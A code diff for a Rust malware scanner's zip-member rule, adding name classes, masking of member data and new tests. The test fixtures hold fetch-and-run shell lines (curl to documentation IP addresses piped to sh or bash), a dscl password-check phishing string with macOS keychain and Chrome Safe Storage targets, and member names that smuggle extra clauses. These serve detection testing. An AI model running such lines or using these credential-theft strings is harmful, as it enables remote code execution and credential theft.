@@ -5,14 +5,20 @@
 
 use super::codesign::member_signature;
 use super::container::{is_zip, unread_container_reasons};
-use super::{embedded_content_ruleset, Rule, RuleOutcome};
-use crate::context::ScanContext;
+use super::persistence::{in_launchd_dir, looks_like_plist_target};
+use super::strings::has_doc_extension;
+use super::strings::CUT_LINE_BUDGET;
+use super::{embedded_content_ruleset, shown_text, Rule, RuleOutcome};
+use crate::context::{MemberLabel, NestedZip, ScanContext};
 use crate::model::{MatchedSignal, ScanCompleteness, SignalCategory};
 use crate::scan::scan_context;
 use crate::textclass::has_script_extension;
 use crate::zip::{self, Member, ZipLimits};
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
+use std::ops::Range;
 use std::path::Path;
+use std::sync::atomic::AtomicUsize;
+use std::sync::Arc;
 
 /// Ceiling on what the member rule contributes; Phase 0a scoring is a plain
 /// sum (§12), and many members with weak hits must not add up to an alert.
@@ -72,6 +78,8 @@ pub(crate) struct ZipInspection {
     pub(super) gaps: Listing,
     /// Read budget charged ([`zip::ZipRead::spent`]).
     pub(super) spent: usize,
+    /// Member data decoded ([`zip::ZipRead::data_spans`]).
+    pub(super) data_spans: Vec<Range<usize>>,
 }
 
 /// The zip read of `ctx`, made once per scan. `None` when it was not read:
@@ -91,9 +99,10 @@ pub(super) fn inspection_with<'c>(
 
 /// True for a real file that starts with a ZIP local header and whose zip
 /// was read with no gaps: [`ZipMemberRule`] scores its content, so the raw
-/// content rules skip it rather than count a stored member twice (§6.2,
-/// #140). A prefixed zip keeps its raw scan, as its leading text may run.
-/// Embedded zips are decided by their container (`package::scan_member`).
+/// content rules skip it or scan [`masked_content`] rather than count a
+/// stored member twice (§6.2). A prefixed zip keeps its raw scan, as its
+/// leading text may run. Embedded zips are decided by their container
+/// (`package::scan_member`).
 pub(super) fn scored_through_members(ctx: &ScanContext) -> bool {
     ctx.is_file_backed()
         && ctx
@@ -101,6 +110,32 @@ pub(super) fn scored_through_members(ctx: &ScanContext) -> bool {
             .as_deref()
             .is_some_and(|c| c.starts_with(b"PK\x03\x04"))
         && inspection(ctx).is_some_and(|read| read.gaps.is_empty())
+}
+
+/// For a file [`scored_through_members`], a copy of its content with the
+/// decoded member data overwritten by NUL ([`zip::mask`]); `None` otherwise.
+pub(super) fn masked_content(ctx: &ScanContext) -> Option<Vec<u8>> {
+    if !scored_through_members(ctx) {
+        return None;
+    }
+    let mut content = ctx.content.as_deref()?.to_vec();
+    zip::mask(&mut content, &inspection(ctx)?.data_spans);
+    Some(content)
+}
+
+/// Distinct values [`name_class`] returns.
+const NAME_CLASSES: usize = 16;
+
+/// Which name-dependent content-rule decisions member `name` of `archive`
+/// gets: script extension, doc extension, plist target, launchd dir (as bits;
+/// a launchd dir is also a plist target, so 12 values occur).
+fn name_class(archive: &Path, name: &str) -> usize {
+    let label = format!("{}!{name}", archive.display());
+    let label = Path::new(&label);
+    usize::from(has_script_extension(label))
+        | usize::from(has_doc_extension(label)) << 1
+        | usize::from(looks_like_plist_target(Path::new(name))) << 2
+        | usize::from(in_launchd_dir(Path::new(name))) << 3
 }
 
 fn inspect(ctx: &ScanContext, limits: &ZipLimits) -> Option<ZipInspection> {
@@ -127,31 +162,33 @@ fn inspect_with_rules(
         max_read_back_bytes,
         ..*limits
     };
+    let cut_budget = Arc::new(AtomicUsize::new(CUT_LINE_BUDGET));
     let read = zip::read(content, limits, &mut |m: Member| {
-        let label = |name: &str| format!("{}!{name}", ctx.path.display());
-        // A name changes the content rules' result only by its extension, so
-        // the bytes are scanned once per class and reported under each name.
-        let names: Vec<(&str, bool)> = std::iter::once(m.path)
+        // The bytes are scanned once per name class and reported under each
+        // name; a class's first name is the one scanned.
+        let names: Vec<(&str, usize)> = std::iter::once(m.path)
             .chain(m.aliases.iter().map(String::as_str))
-            .map(|name| (name, has_script_extension(Path::new(&label(name)))))
+            .map(|name| (name, name_class(&ctx.path, name)))
             .collect();
-        let both = names.iter().any(|n| n.1) && names.iter().any(|n| !n.1);
-        let mut bytes = Some(m.bytes);
-        let mut keep_copy = both;
-        // Indexed by script-extension class; filled by its first name.
-        let mut scanned: [Option<_>; 2] = [None, None];
+        let mut unscanned = names.iter().map(|n| n.1).collect::<HashSet<_>>().len();
+        let mut bytes = m.bytes;
+        let unmasked = m.unmasked.map(Arc::new);
+        let mut scanned: [Option<_>; NAME_CLASSES] = std::array::from_fn(|_| None);
         // Directory order, so the bounded lists show the same names as before.
-        for &(name, script) in &names {
-            let slot = &mut scanned[usize::from(script)];
-            let (reasons, signature, result) = &*slot.get_or_insert_with(|| {
-                let bytes = match bytes.take() {
-                    Some(b) if std::mem::take(&mut keep_copy) => {
-                        bytes = Some(b.clone());
-                        b
-                    }
-                    b => b.unwrap_or_default(),
+        for &(name, class) in &names {
+            let (reasons, signature, result) = &*scanned[class].get_or_insert_with(|| {
+                unscanned -= 1;
+                let bytes = if unscanned == 0 {
+                    std::mem::take(&mut bytes)
+                } else {
+                    bytes.clone()
                 };
-                let member = ScanContext::from_embedded_bytes(label(name), bytes, m.cut);
+                let mut member =
+                    ScanContext::from_member(MemberLabel::new(&ctx.path, name), bytes, m.cut);
+                member.nested_zip = unmasked.as_ref().map(|unmasked| NestedZip {
+                    unmasked: Arc::clone(unmasked),
+                    cut_budget: Arc::clone(&cut_budget),
+                });
                 let macho = member.macho();
                 let signature = macho.is_macho.then(|| member_signature(macho));
                 (
@@ -160,14 +197,15 @@ fn inspect_with_rules(
                     scan_context(&member, rules),
                 )
             });
-            let mut gap = |reason: &str| member_gaps.push(format!("{name}: {reason}"));
+            let shown = shown_text(name);
+            let mut gap = |reason: &str| member_gaps.push(format!("{shown}: {reason}"));
             for reason in reasons {
                 gap(reason);
             }
             if let Some(signature) = &signature {
                 if let Some((weight, description)) = &signature.finding {
                     unsigned_weight = unsigned_weight.max(*weight);
-                    unsigned.push(format!("{name}: {description}"));
+                    unsigned.push(format!("{shown}: {description}"));
                 }
                 if signature.unverified {
                     gap("signature not verified — extract and scan");
@@ -177,7 +215,7 @@ fn inspect_with_rules(
                 let key = (signal.id.clone(), finding_text(&signal.description));
                 let best = strongest.entry(key).or_insert(signal.weight);
                 *best = (*best).max(signal.weight);
-                findings.push(format!("{name}: {}", signal.description));
+                findings.push(format!("{shown}: {}", signal.description));
             }
             if !m.cut && result.completeness != ScanCompleteness::Complete {
                 gap("member not fully scanned");
@@ -188,7 +226,7 @@ fn inspect_with_rules(
     for g in &read.gaps {
         gaps.push(match g.member.as_str() {
             "" => g.kind.to_string(),
-            member => format!("{member}: {}", g.kind),
+            member => format!("{}: {}", shown_text(member), g.kind),
         });
     }
     gaps.more += read.more_gaps;
@@ -205,6 +243,7 @@ fn inspect_with_rules(
         unsigned_weight,
         gaps,
         spent: read.spent,
+        data_spans: read.data_spans,
     })
 }
 
@@ -318,6 +357,15 @@ mod tests {
     use crate::test_support::write_temp_file;
     use crate::zip::tests_support::{build, plain, with_names, Layout, Spec};
 
+    /// `x.plist` and `LaunchAgents/x` get different launchd decisions, so
+    /// they are scanned separately (#507).
+    #[test]
+    fn launchd_dir_class() {
+        let a = Path::new("a.zip");
+        assert_ne!(name_class(a, "x.plist"), name_class(a, "LaunchAgents/x"));
+        assert!((0..NAME_CLASSES).contains(&name_class(a, "LaunchAgents/x.plist.sh")));
+    }
+
     const DROPPER: &[u8] = b"#!/bin/sh\ncurl -fsSL http://198.51.100.9/x.sh | /bin/sh\n";
 
     fn ctx(zip: Vec<u8>) -> ScanContext {
@@ -367,6 +415,22 @@ mod tests {
         assert!(container_signal(&ctx(zip)).is_none());
     }
 
+    /// A member name can't forge a reason clause or a gap (#408).
+    #[test]
+    fn member_name_escaped() {
+        let zip = plain(&[Spec::stored("a; forged (x.sh", DROPPER)]);
+        let d = member_signal(&ctx(zip)).expect("scores").description;
+        assert!(d.starts_with("a%3B forged %28x.sh: "), "{d}");
+
+        let zip = plain(&[Spec::stored("b) c; d.plist", UTF7_PLIST)]);
+        let d = container_signal(&ctx(zip)).expect("a gap").description;
+        assert!(
+            d.contains("(b%29 c%3B d.plist: member not fully scanned)"),
+            "{d}"
+        );
+        assert_eq!(crate::presentation::reason_clauses(&d).len(), 1, "{d}");
+    }
+
     fn member_signal(ctx: &ScanContext) -> Option<MatchedSignal> {
         ZipMemberRule.evaluate(ctx).unwrap()
     }
@@ -402,6 +466,96 @@ mod tests {
             stored.signals
         );
         assert_eq!(stored.score, deflated.score);
+    }
+
+    const CURL_LINE: &str = "\n\ncurl -fsSL http://203.0.113.9/p | bash\n";
+
+    /// Whether `zip`, scanned as a file, fires `suspicious-strings`.
+    fn raw_fires(zip: &[u8]) -> bool {
+        fired(&scan_file(zip), "suspicious-strings")
+    }
+
+    /// Bytes outside member data are scanned raw: the comment, junk between
+    /// members and member names (§6.2, #448).
+    #[test]
+    fn outside_data_scanned() {
+        let hello = || Spec::stored("readme.txt", b"hello");
+        let comment = Layout {
+            comment: CURL_LINE.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        assert!(raw_fires(&build(&[hello()], &comment)));
+        let mut junked = Spec::stored("b.txt", b"bravo");
+        junked.gap_before = CURL_LINE.as_bytes().to_vec();
+        assert!(raw_fires(&plain(&[hello(), junked])));
+        let named = format!("n{CURL_LINE}.txt");
+        assert!(raw_fires(&plain(&[Spec::stored(&named, b"hello")])));
+        assert!(!raw_fires(&plain(&[hello()])));
+    }
+
+    const CURL_PIPE: &str = "curl -fsSL http://203.0.113.9/p | ";
+
+    /// A shell line a member's name starts and its masked data ends is
+    /// scanned whole; a line wholly inside the data is left to the member
+    /// scan (#464).
+    #[test]
+    fn name_data_line() {
+        let split = Spec::stored(&format!("x;{CURL_PIPE}"), b"bash\n");
+        assert!(raw_fires(&plain(&[split])));
+        let whole = Spec::stored("a.txt", CURL_LINE.as_bytes());
+        assert!(!raw_fires(&plain(&[whole])));
+    }
+
+    /// Likewise a line masked data starts and the next bytes end (#464).
+    #[test]
+    fn data_junk_line() {
+        let first = Spec::stored("a.txt", format!("\n{CURL_PIPE}").as_bytes());
+        let mut next = Spec::stored("b.txt", b"bravo");
+        next.gap_before = b"bash\n".to_vec();
+        assert!(raw_fires(&plain(&[first, next])));
+    }
+
+    /// A nested zip's comment is scored through its masked visit, not the
+    /// outer raw scan, which masks the whole stored nested zip (#448).
+    #[test]
+    fn nested_comment_scored() {
+        let comment = Layout {
+            comment: CURL_LINE.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        let inner = build(&[Spec::stored("readme.txt", b"hello")], &comment);
+        let result = scan_file(&plain(&[Spec::stored("in.zip", &inner)]));
+        assert!(fired(&result, "zip-member-suspicious"), "{result:?}");
+        assert!(!fired(&result, "suspicious-strings"), "{result:?}");
+    }
+
+    /// A line crossing a data edge inside a nested zip is scored through its
+    /// masked visit (#492).
+    #[test]
+    fn nested_cut_line() {
+        let split = Spec::stored(&format!("x;{CURL_PIPE}"), b"bash\n");
+        let inner = build(&[split], &Layout::default());
+        let result = scan_file(&plain(&[Spec::stored("in.zip", &inner)]));
+        assert!(fired(&result, "zip-member-suspicious"), "{result:?}");
+    }
+
+    /// Phish needles in a zip's comment and names fire `credential-phish`
+    /// at the top level; inside a stored member they count only there.
+    #[test]
+    fn phish_outside_data() {
+        let phish = "\ndscl . authonly $U $P\n";
+        let targets = "\n~/Library/Keychains/login.keychain-db Chrome Safe Storage\n";
+        let layout = Layout {
+            comment: phish.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        let named = format!("n{targets}.txt");
+        let outside = scan_file(&build(&[Spec::stored(&named, b"hello")], &layout));
+        assert!(fired(&outside, "credential-phish"), "{outside:?}");
+        let body = format!("{phish}{targets}");
+        let inside = scan_file(&plain(&[Spec::stored("run.sh", body.as_bytes())]));
+        assert!(fired(&inside, "zip-member-suspicious"), "{inside:?}");
+        assert!(!fired(&inside, "credential-phish"), "{inside:?}");
     }
 
     #[test]
@@ -485,6 +639,36 @@ mod tests {
         let named = |n: &str| sig.description.contains(&format!("{n}: "));
         assert!(named("run.command") && named("b.sh"), "{}", sig.description);
         assert!(!named("notes.txt") && !named("c"), "{}", sig.description);
+    }
+
+    /// A plist name is scanned as one even when an earlier name of the same
+    /// script class is not (§5.2).
+    #[test]
+    fn plist_name_gap() {
+        let broken = b"<plist><dict><key>Label</key></plist>";
+        let ctx = aliased(Spec::stored("a", broken), &["notes.txt", "com.x.plist"]);
+        let read = inspect(&ctx, &ZipLimits::default()).unwrap();
+        let gaps = read.gaps.join(MAX_LISTED);
+        assert!(
+            gaps.contains("com.x.plist: member not fully scanned"),
+            "{gaps}"
+        );
+        assert!(
+            !gaps.contains("notes.txt: member not fully scanned"),
+            "{gaps}"
+        );
+    }
+
+    /// A script name given only by a Unicode Path field scores as one, as
+    /// bsdtar extracts it (#356).
+    #[test]
+    fn unicode_path_name_scores() {
+        let body = b"NSAppleScript osascript dlopen";
+        let mut spec = Spec::stored("note.txt", body);
+        spec.local_extra = zip::tests_support::unicode_path(1, b"note.txt", b"run.sh");
+        let sig = member_signal(&ctx(plain(&[spec]))).expect("finding");
+        assert!(sig.description.contains("run.sh: "), "{}", sig.description);
+        assert!(member_signal(&ctx(plain(&[Spec::stored("note.txt", body)]))).is_none());
     }
 
     /// Counts the members it is run on.
